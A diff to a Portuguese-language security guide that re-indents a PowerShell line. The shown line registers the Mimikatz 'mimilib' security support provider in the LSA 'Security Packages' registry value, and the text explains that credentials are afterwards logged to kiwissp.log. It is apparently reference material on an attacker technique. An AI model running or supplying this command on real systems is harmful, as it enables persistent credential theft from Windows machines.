@@ -19,7 +19,7 @@ Um valor existente típico pode conter pacotes como `kerberos`, `msv1_0`, `schan
 Anexe `mimilib` sem substituir os pacotes existentes:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Após uma reinicialização, o pacote é carregado no LSA, e as credenciais capturadas posteriormente são gravadas em `C:\Windows\System32\kiwissp.log` por esta implementação.<sup>[[2]](#references)[[3]](#references)</sup>
